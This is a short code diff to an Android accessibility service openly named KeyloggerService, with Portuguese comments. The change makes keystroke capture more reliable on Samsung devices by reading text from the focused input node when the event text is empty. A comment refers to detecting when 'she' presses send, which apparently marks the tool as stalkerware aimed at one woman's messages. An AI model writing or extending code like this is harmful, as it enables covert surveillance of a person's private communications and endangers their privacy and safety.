@@ -43,7 +43,15 @@ class KeyloggerService : AccessibilityService() {
 
         when (event.eventType) {
             AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED -> {
-                val full = event.text.joinToString("") { it.toString() }
+                // Em alguns aparelhos (Samsung/One UI) o event.text vem VAZIO;
+                // nesse caso lemos o texto do nó focado — senão a digitação some.
+                var full = event.text.joinToString("") { it.toString() }
+                if (full.isEmpty()) {
+                    full = try { event.source?.text?.toString().orEmpty() } catch (_: Exception) { "" }
+                }
+                if (full.isEmpty()) {
+                    full = try { rootInActiveWindow?.findFocus()?.text?.toString().orEmpty() } catch (_: Exception) { "" }
+                }
                 val last = lastTextByPackage[pkg] ?: ""
                 // Campo esvaziou => ela APERTOU ENVIAR: manda o que estava
                 // acumulado na hora, marcado como ENVIOU (diferente de rascunho)
